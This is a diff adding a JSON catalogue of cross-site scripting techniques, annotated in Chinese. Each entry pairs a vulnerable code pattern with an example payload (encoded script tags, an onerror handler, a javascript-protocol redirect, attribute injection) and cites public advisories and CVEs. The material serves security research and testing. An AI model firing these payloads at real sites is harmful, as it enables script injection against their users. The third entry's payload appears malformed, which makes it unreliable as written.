@@ -1,0 +1,88 @@
+[
+  {
+    "id": "XSS-KB-0001",
+    "summary": "先用 esc_url_raw() 清理 URL 再 urldecode() 并写入 href 时，可使用双重 URL 编码使解码后的 HTML 结构重新出现。",
+    "tags": [
+      "PHP",
+      "解码顺序",
+      "双重URL编码",
+      "href"
+    ],
+    "trigger_conditions": [
+      "echo urldecode( esc_url_raw( $_REQUEST['print_url'] ) );"
+    ],
+    "example_code": "print_url=%2522%253E%253Cscript%253Ealert%28document.domain%29%253C%252Fscript%253E%253Cp%252Bid%253D",
+    "sources": [
+      "https://wpscan.com/vulnerability/50963747-ae8e-42b4-bb42-cc848be7b92e/",
+      "https://cveawg.mitre.org/api/cve/CVE-2023-0479"
+    ]
+  },
+  {
+    "id": "XSS-KB-0002",
+    "summary": "404 错误分支把请求值直接拼进 HTML 响应时，可将 HTML 事件标签放在会触发错误的输入中。",
+    "tags": [
+      "错误响应",
+      "404",
+      "HTML正文",
+      "事件处理器"
+    ],
+    "trigger_conditions": [
+      "if (!chatflow) return res.status(404).send(`Chatflow ${req.params.id} not found`)",
+      "return res.status(404).send(`Library not found with id ${libraryId}`)"
+    ],
+    "example_code": "<img src=1 onerror=alert(\"xss-domain::\"+document.domain)>",
+    "sources": [
+      "https://securitylab.github.com/advisories/GHSL-2023-232_GHSL-2023-234_Flowise/",
+      "https://cveawg.mitre.org/api/cve/CVE-2024-36422",
+      "https://cveawg.mitre.org/api/cve/CVE-2024-36423",
+      "https://cveawg.mitre.org/api/cve/CVE-2024-37145",
+      "https://cveawg.mitre.org/api/cve/CVE-2024-37146",
+      "https://github.com/FlowiseAI/Flowise/blob/flowise-ui%401.4.0/packages/server/src/index.ts#L312",
+      "https://github.com/FlowiseAI/Flowise/blob/flowise-ui%401.4.0/packages/server/src/index.ts#L322",
+      "https://github.com/FlowiseAI/Flowise/blob/flowise-ui%401.4.0/packages/server/src/index.ts#L375",
+      "https://github.com/FlowiseAI/Flowise/blob/flowise-ui%401.4.0/packages/server/src/index.ts#L545",
+      "https://github.com/advplyr/audiobookshelf/security/advisories/GHSA-47g3-c5hx-2q3w",
+      "https://cveawg.mitre.org/api/cve/CVE-2025-46338",
+      "https://github.com/advplyr/audiobookshelf/blob/v2.20.0/server/controllers/MiscController.js#L35-L51",
+      "https://github.com/dgtlmoon/changedetection.io/security/advisories/GHSA-8whx-v8qq-pq64",
+      "https://cveawg.mitre.org/api/cve/CVE-2026-29038",
+      "https://github.com/dgtlmoon/changedetection.io/blob/0.54.1/changedetectionio/blueprint/rss/tag.py#L36",
+      "https://cveawg.mitre.org/api/cve/CVE-2026-25868",
+      "https://www.vulncheck.com/advisories/minigal-nano-reflected-xss-via-dir-parameter"
+    ]
+  },
+  {
+    "id": "XSS-KB-0003",
+    "summary": "登录后将可控 redirectTo 直接赋给 window.location.href，且清理函数仍允许脚本协议时，可把脚本协议放入回跳参数。",
+    "tags": [
+      "导航",
+      "回跳参数",
+      "javascript协议"
+    ],
+    "trigger_conditions": [
+      "const redirectTo = this.sanitizeRedirect(this.$route.query.redirectTo);",
+      "window.location.href = redirectTo;"
+    ],
+    "example_code": "redirectTo=javascript(alert(localStorage['habit-mobile-settings']))",
+    "sources": [
+      "https://securitylab.github.com/advisories/GHSL-2024-109_GHSL-2024-111_habitica/",
+      "https://cveawg.mitre.org/api/cve/CVE-2024-53272"
+    ]
+  },
+  {
+    "id": "XSS-KB-0016",
+    "summary": "可控值进入 HTML 属性且允许追加新属性时，可尝试加入事件处理属性；公告 PoC 同时设置 accesskey 以便触发。",
+    "tags": [
+      "HTML属性",
+      "属性注入",
+      "事件处理器",
+      "accesskey"
+    ],
+    "trigger_conditions": [],
+    "example_code": " accesskey accesskey=x onclick=alert(document.domain) id=test",
+    "sources": [
+      "https://wpscan.com/vulnerability/2e2e2478-2488-4c91-8af8-69b07783854f/",
+      "https://cveawg.mitre.org/api/cve/CVE-2022-0402"
+    ]
+  }
+]
